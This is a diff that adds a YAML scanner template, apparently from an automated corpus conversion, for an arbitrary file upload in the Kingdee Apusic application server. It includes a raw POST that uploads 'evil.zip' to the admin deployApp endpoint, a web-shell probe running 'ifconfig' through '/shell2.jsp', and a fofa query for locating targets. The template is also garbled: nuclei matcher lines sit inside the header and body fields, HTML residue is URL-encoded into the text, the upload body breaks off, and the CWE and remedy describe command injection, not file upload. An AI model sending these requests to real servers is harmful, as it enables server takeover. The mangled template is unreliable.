@@ -1,0 +1,137 @@
+Id:
+VulnIde: 'vuln-Tss-4949'
+Name: '金蝶-Apusic-任意文件上传-deployApp'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/shell2.jsp?pwd=admin&cmd=ifconfig'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      matchers-condition: and
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - 'status_code_2==200 && contains(body_2, "eth0")'
+      %3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】金蝶-Apusic-任意文件上传-deployApp
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: kingdee-Apusic-deployApp-upload
+  info:
+   name: 金蝶 Apusic 应用服务器任意文件上传漏洞
+   author: rain
+   severity: high
+   description: 金蝶 Apusic 应用服务器存在一个任意文件上传漏洞，攻击者可以通过构造恶意请求上传恶意文件到服务器，导致远程代码执行，危及服务器安全。
+   tags:
+   - file-upload
+   - kingdee
+   metadata:
+   fofa-query: app="Apusic应用服务器"
+  http:
+   - raw:
+   - |
+   POST /admin//protect/application/deployApp HTTP/1.1
+   Host: {{Hostname}}
+   User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+   Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryd9acIBdVuqKWDJbd
+   Accept-Encoding: gzip
+   ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+   Content-Disposition: form-data; name="appName"
+   111
+   ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+   Content-Disposition: form-data; name="deployInServer"
+   false
+   ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+   Content-Disposition: form-data; name="clientFile"; filename="evil.zip"
+   Content-Type: application/x-zip-compressed
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6325）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106325
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶-Apusic-任意文件上传-deployApp
+    Description: |
+      【语料描述】金蝶-Apusic-任意文件上传-deployApp
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E %3Cpre class="brush:bash;toolbar:false"%3Eid: kingdee-Apusic-deployApp-upload
+      info:
+       name: 金蝶 Apusic 应用服务器任意文件上传漏洞
+       author: rain
+       severity: high
+       description: 金蝶 Apusic 应用服务器存在一个任意文件上传漏洞，攻击者可以通过构造恶意请求上传恶意文件到服务器，导致远程代码执行，危及服务器安全。
+       tags:
+       - file-upload
+       - kingdee
+       metadata:
+       fofa-query: app="Apusic应用服务器"
+      http:
+       - raw:
+       - |
+       POST /admin//protect/application/deployApp HTTP/1.1
+       Host: {{Hostname}}
+       User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+       Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryd9acIBdVuqKWDJbd
+       Accept-Encoding: gzip
+       ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+       Content-Disposition: form-data; name="appName"
+       111
+       ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+       Content-Disposition: form-data; name="deployInServer"
+       false
+       ------WebKitFormBoundaryd9acIBdVuqKWDJbd
+       Content-Disposition: form-data; name="clientFile"; filename="evil.zip"
+       Content-Type: application/x-zip-compressed
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6325）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6325)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6325). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
